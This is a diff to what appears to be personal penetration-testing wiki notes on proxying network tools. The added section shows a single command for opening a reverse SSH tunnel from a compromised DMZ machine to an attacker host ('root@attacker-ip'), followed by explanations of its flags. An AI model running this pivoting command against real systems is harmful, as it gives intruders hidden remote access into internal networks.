@@ -1,3 +1,10 @@
 ## Goals
 * To complement the [dynamic port forwarding](https://github.com/lethanhtung01011980/Notes/wiki/SSH-tunneling#dynamic-port-forwarding)
 * To run any network tool through HTTP, SOCKS4, and SOCKS5 proxies.
+
+## Connect to DMZ networks via compromised DMZ PC
+Create reverse SSH tunnel from compromised DMZ PC to attacker PC
+* ssh -f -N root@attacker-ip -R 2222:127.0.0.1:22 
+* -f: To run in background
+* -N: Do not execute remote command. For port forwarding.
+8 -R: Reverse
